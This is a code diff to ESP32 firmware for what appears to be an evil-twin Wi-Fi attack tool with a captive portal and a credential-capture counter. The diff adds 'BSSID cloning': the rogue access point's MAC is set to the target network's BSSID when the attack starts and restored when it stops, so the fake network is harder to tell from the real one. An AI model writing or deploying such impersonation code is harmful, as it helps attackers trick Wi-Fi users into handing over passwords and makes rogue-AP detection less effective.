@@ -90,6 +90,8 @@ static volatile int s_et_cap_count = 0;
 static char s_et_portal_url[64];
 static char s_et_dns_ip[16];
 static char s_et_template_path[64] = "/littlefs/tpl_generic.html";
+static uint8_t s_et_orig_ap_mac[6];
+static bool s_et_ap_mac_saved = false;
 static volatile bool s_et_dns_run = false;
 static wifi_config_t s_et_saved_ap;
 static bool s_et_have_saved = false;
@@ -4859,6 +4861,12 @@ static esp_err_t cyber_et_start_handler(httpd_req_t *req) {
     for (int i = 0; i < 10 && s_sta_connected; i++) vTaskDelay(pdMS_TO_TICKS(100));
     esp_wifi_set_channel(s_et_channel, WIFI_SECOND_CHAN_NONE);
 
+    /* BSSID Clone: AP ka MAC target AP ke BSSID par set karo (original save) */
+    if (!s_et_ap_mac_saved) {
+        if (esp_wifi_get_mac(WIFI_IF_AP, s_et_orig_ap_mac) == ESP_OK) s_et_ap_mac_saved = true;
+    }
+    esp_wifi_set_mac(WIFI_IF_AP, s_et_bssid);
+
     wifi_config_t apcfg;
     memset(&apcfg, 0, sizeof(apcfg));
     int sl = (int)strlen(s_et_ssid); if (sl > 32) sl = 32;
@@ -4896,6 +4904,10 @@ static esp_err_t cyber_et_stop_handler(httpd_req_t *req) {
     s_et_verify_state = 0;
     vTaskDelay(pdMS_TO_TICKS(700));
     if (s_sta_connected) { esp_wifi_disconnect(); vTaskDelay(pdMS_TO_TICKS(200)); }
+    if (s_et_ap_mac_saved) {
+        esp_wifi_set_mac(WIFI_IF_AP, s_et_orig_ap_mac);
+        s_et_ap_mac_saved = false;
+    }
     if (s_et_have_saved) {
         if (s_et_saved_chan) esp_wifi_set_channel(s_et_saved_chan, WIFI_SECOND_CHAN_NONE);
         esp_wifi_set_config(WIFI_IF_AP, &s_et_saved_ap);
